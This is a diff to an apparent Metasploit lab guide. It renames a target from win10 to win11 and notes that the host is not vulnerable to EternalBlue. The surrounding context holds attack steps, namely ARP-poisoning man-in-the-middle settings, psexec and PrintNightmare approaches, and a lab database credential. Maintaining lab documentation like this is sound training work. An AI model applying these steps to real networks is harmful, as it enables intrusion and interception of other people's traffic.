@@ -255,7 +255,7 @@ run
 
 ### EternalBlue — MS17-010 (SMB)
 
-EternalBlue exploits a buffer overflow in the SMBv1 protocol. Only run against systems in your lab that are confirmed vulnerable.
+EternalBlue exploits a buffer overflow in the SMBv1 protocol. Only run against systems in your lab that are confirmed vulnerable. The lab's Windows 11 workstation is not one of them.
 
 ```bash
 # Verify target is vulnerable first
@@ -682,7 +682,7 @@ run
 # ARP spoof + packet capture (useful for MITM in flat network)
 use auxiliary/spoof/arp/arp_poisoning
 set SHOST 172.28.128.21    # Spoof as DC
-set DHOSTS 172.28.128.30   # Target: win10
+set DHOSTS 172.28.128.30   # Target: win11
 set INTERFACE eth1
 run
 
@@ -880,7 +880,7 @@ set AutoRunScript migrate -n explorer.exe
 
 | Target | IP | Best Metasploit Approach |
 |--------|----|--------------------------|
-| win10 | 172.28.128.30 | psexec with credentials, EternalBlue if vulnerable |
+| win11 | 172.28.128.30 | psexec with credentials |
 | db01 | 172.28.128.23 | mssql_exec / mssql_payload with sa:SaAdmin123! |
 | print01 | 172.28.128.73 | PrintNightmare CVE-2021-34527 |
 | juice-shop | 172.28.128.15 | Web exploitation via http modules |
@@ -892,7 +892,7 @@ set AutoRunScript migrate -n explorer.exe
 | juice-shop | 172.28.40.15 | 40 | http_* modules |
 | db01 | 172.28.10.23 | 10 | mssql_* modules |
 | print01 | 172.28.30.73 | 30 | PrintNightmare |
-| win10 | 172.28.20.30 | 20 | psexec, pivot through to VLAN 30 |
+| win11 | 172.28.20.30 | 20 | psexec, pivot through to VLAN 30 |
 
 ---
 
